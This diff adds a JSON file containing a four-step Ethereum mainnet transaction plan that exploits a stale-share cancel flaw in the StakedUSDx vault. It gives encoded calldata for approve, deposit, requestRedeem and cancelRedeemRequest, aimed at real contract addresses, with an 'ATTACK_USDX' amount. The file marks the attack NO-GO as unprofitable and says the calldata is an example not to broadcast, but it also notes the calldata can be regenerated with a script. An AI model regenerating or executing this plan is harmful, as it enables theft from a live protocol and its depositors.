@@ -1,0 +1,54 @@
+{
+  "chainId": 1,
+  "name": "EX-03 Axis StakedUSDx stale-share cancel (conditional; NO-GO)",
+  "status": "NO-GO (no_go): third-party deposit trigger not manufacturable; live circulating USDx cap makes optimized conditional gain <=3.40 USDx gross (<$5); under $500 budget gain ~1.5e-7 USDx. Example calldata only, do NOT broadcast.",
+  "from": "0x000000000000000000000000000000000000a11c",
+  "note": "Example EOA address 0x...a11c is a placeholder; calldata uses that example. Regenerate with your own address and current shares/requestId via run.sh / forge script. Unsigned: no keys/signatures included.",
+  "steps": [
+    {
+      "step": 0,
+      "description": "USDx.approve(StakedUSDx, amount) \u2014 example ATTACK_USDX=3,000,000e18",
+      "to": "0xa1fA7777974312f7d801A8880714a218F76233f8",
+      "value": "0",
+      "selector": "0x095ea7b3",
+      "data": "0x095ea7b3000000000000000000000000eb892628d1e58bc475a6dcb7f5dbc4f591632aa4000000000000000000000000000000000000000000027b46536c66c8e3000000",
+      "gas": "100000"
+    },
+    {
+      "step": 1,
+      "description": "StakedUSDx.deposit(assets=3,000,000e18, receiver=example EOA)",
+      "to": "0xEB892628D1E58BC475A6dCB7F5dBC4F591632AA4",
+      "value": "0",
+      "selector": "0x6e553f65",
+      "data": "0x6e553f65000000000000000000000000000000000000000000027b46536c66c8e3000000000000000000000000000000000000000000000000000000000000000000a11c",
+      "gas": "250000",
+      "expected_shares_at_pin": "2820054455681011982098896",
+      "note": "shares depend on live exchangeRate; recompute previewDeposit"
+    },
+    {
+      "step": 2,
+      "description": "StakedUSDx.requestRedeem(shares, controller=example EOA, owner=example EOA) \u2014 burns shares, creates PENDING request",
+      "to": "0xEB892628D1E58BC475A6dCB7F5dBC4F591632AA4",
+      "value": "0",
+      "selector": "0x7d41c86e",
+      "data": "0x7d41c86e00000000000000000000000000000000000000000002552b7557a904fbad61d0000000000000000000000000000000000000000000000000000000000000a11c000000000000000000000000000000000000000000000000000000000000a11c",
+      "gas": "300000",
+      "expected_request_id_at_pin": 435
+    },
+    {
+      "step": 3,
+      "description": "StakedUSDx.cancelRedeemRequest(requestId, controller=example EOA) \u2014 only after a third-party deposit while PENDING; guarded by MIN_PROFIT_USDX in script",
+      "to": "0xEB892628D1E58BC475A6dCB7F5dBC4F591632AA4",
+      "value": "0",
+      "selector": "0x2b9d9c1f",
+      "data": "0x2b9d9c1f00000000000000000000000000000000000000000000000000000000000001b3000000000000000000000000000000000000000000000000000000000000a11c",
+      "gas": "250000"
+    }
+  ],
+  "addresses": {
+    "USDx": "0xa1fA7777974312f7d801A8880714a218F76233f8",
+    "StakedUSDx": "0xEB892628D1E58BC475A6dCB7F5dBC4F591632AA4",
+    "sUSDx_Curve_pool": "0x1C9A0b9bFF066756c4586CB6711483Cfa9f281eE",
+    "USDx_USDT_Curve_pool": "0xE521BA88837B2726E5343ccA91adA6f19F356C45"
+  }
+}
